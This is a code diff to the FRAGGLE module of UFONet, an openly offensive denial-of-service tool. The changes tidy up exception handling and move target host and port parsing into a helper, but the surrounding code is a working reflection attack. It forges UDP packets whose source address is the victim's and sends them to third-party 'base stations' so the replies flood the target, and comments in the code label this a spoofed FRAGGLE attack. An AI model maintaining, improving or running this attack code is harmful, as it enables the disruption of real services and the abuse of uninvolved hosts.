@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core._target import target_host_port
 import sys, random, socket
 import urllib.parse
 try:
@@ -33,7 +34,7 @@ def sIP(base_stations): # extract 'base stations'
         try:
             s_zombie_ip = socket.gethostbyname(url.netloc)
             bs[s_zombie] = s_zombie_ip # add to dict of resolved domains
-        except:
+        except Exception:
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -42,7 +43,7 @@ def sIP(base_stations): # extract 'base stations'
                 for rd in a:
                     s_zombie_ip = str(rd)
                 bs[s_zombie] = s_zombie_ip # add to dict of resolved domains
-            except:
+            except Exception:
                 s_zombie_ip = s_zombie
     else:
         s_zombie_ip = bs.get(s_zombie)
@@ -66,35 +67,30 @@ def fraggleize(ip, sport, rounds):
             IP_p = IP()
             try:
                 IP_p.src = ip # UDP 'broadcast' package carring fraudulent (spoofed) source IP belonging to target (aka FRAGGLE attack)
-            except:
+            except Exception:
                 print("[Error] [AI] [FRAGGLE] Imposible to resolve IP from target! -> [Aborting!]\n")
                 break
             try:
                 IP_p.dst = s_zombie_ip
-            except:
+            except Exception:
                 print("[Error] [AI] [FRAGGLE] Imposible to resolve IP from 'base station' -> [Aborting!]\n")
                 break
             try:
                 send(IP_p/UDP(), verbose=0)
                 print("[Info] [AI] [FRAGGLE] Redirecting 'base station' ["+str(n)+"] ["+str(s_zombie_ip)+"] -> [RE-FLUXING!]")
                 time.sleep(1) # sleep time required for balanced sucess
-            except:
+            except Exception:
                 print("[Error] [AI] [FRAGGLE] Failed to redirect 'base station' ["+str(n)+"] ["+str(s_zombie_ip)+"]")
-    except:
+    except Exception:
         print("[Error] [AI] [FRAGGLE] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class FRAGGLE(object):
     def attacking(self, target, rounds):
         print("[Info] [AI] UDP Broadcast (FRAGGLE) is redirecting: [" , rounds, "base stations ]")
-        if target.startswith('http://'):
-            target = target.replace('http://','')
-            sport = 80
-        elif target.startswith('https://'):
-            target = target.replace('https://','')
-            sport = 443
+        target, sport = target_host_port(target)
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except Exception:
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -103,7 +99,7 @@ class FRAGGLE(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [FRAGGLE] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
